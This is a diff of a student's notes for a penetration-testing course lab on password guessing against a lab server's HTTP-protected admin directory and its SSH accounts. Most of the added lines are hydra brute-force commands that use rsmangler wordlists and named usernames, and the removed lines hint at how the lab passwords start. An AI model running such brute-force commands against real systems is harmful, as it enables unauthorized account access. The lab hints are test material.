@@ -75,9 +75,15 @@ Go to chrome in kali box
 enter the following in search bar
 10.0.5.21/admin
 ```
+* 💡Kali has multiple tools to script password guessing logins.  Medusa, ncrack and hydra are all options.  Take a few minutes to assess all three tools and pick one.  You've already used hydra so feel free to try another tool, though hydra should work for this lab.
 
+## Cracking the http password
+* The usernames for our http password protected case will be just the first names for our characters.  Such as samwise, pippen, bilbo and frodo.
+* Start with one of the group member's output lists from rsmangler to try and guess passwords on the target server.  
 
-deliverbale 5:
+💣hydra will give you a false positive if you fail to terminate the protected directory with a /  Make sure to test positives with a browser navigating to the the actual site.
+
+Deliverable 5.  For at least 3 shire staff, bypass authentication on the protected directory using the tool of your choice.  Provide screenshot(s) showing the tool execution and the guessed password. (Make sure you validate all of these work)
 * used hydra
 ```
 hydra -l bilbo -P bilbo.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
@@ -86,11 +92,29 @@ hydra -l pippin -P pippin.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
 hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
 # commands will take a bit of time to do its thing
 ```
+* Go back to link from Deliverable 4 and test all the passwords
+* Deliverable 5: hydra commands + successful logins
+
+## Brute Forcing System Accounts
+* Brute-forcing web logins can be much faster than some other services.  SSH, for example, will often tear-down sessions after 3 failed logins which can slow down password guessing attacks.
+* The target server also has SSH login accounts for the same staff members though their names are formatted first.lastname. (pippin is a nickname (not a first name) and wouldn't be used) 
+
+* Deliverable 6.  Submit screenshots of your tool of choice reporting successful ssh password guesses of at least 3 member's linux accounts.
+* In terminal
+```
+hydra -l bilbo -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l frodo -P frodo.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l pippin -P pippin.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l samwise -P samwise.mangled.txt 10.0.5.21 -t 4 ssh
 
 
-//Frodo pass starts with capital F
-Samwise http  pass starts with Capital R
-bilbo capital R
+
+ssh bilbo@10.0.5.21
+ssh frodo@10.0.5.21
+ssh pippin@10.0.5.21
+ssh samwise@10.0.5.21
+
+```
 
 
 
